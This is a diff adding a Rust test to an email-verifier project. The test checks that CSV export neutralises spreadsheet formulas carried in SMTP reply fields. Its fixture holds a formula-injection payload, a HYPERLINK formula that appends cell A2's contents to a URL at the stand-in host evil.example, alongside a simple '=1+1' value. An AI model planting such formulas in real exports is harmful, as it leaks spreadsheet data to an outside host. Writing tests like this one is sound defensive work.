@@ -157,3 +157,25 @@ fn only_one_utf8_bom_is_removed() {
         ["a@example.com"]
     );
 }
+
+#[test]
+fn result_csv_neutralizes_formulas_from_smtp_replies() {
+    use email_verifier::verifier::VerificationResult;
+    let result: VerificationResult = serde_json::from_value(serde_json::json!({
+        "email": "=1+1@example.com",
+        "is_valid": true,
+        "status_code": "valid",
+        "message": "=HYPERLINK(\"https://evil.example/?\"&A2,\"click\")",
+        "is_catchall": false,
+        "mx_record": "mx.example.com",
+        "smtp_code_internal": 250,
+        "verification_steps": []
+    }))
+    .unwrap();
+    let csv = String::from_utf8(email_verifier::files::result_csv(&[result]).unwrap()).unwrap();
+    let row = csv.lines().nth(1).unwrap();
+    assert!(
+        row.starts_with("'=1+1@example.com,valid,\"'=HYPERLINK("),
+        "{row}"
+    );
+}
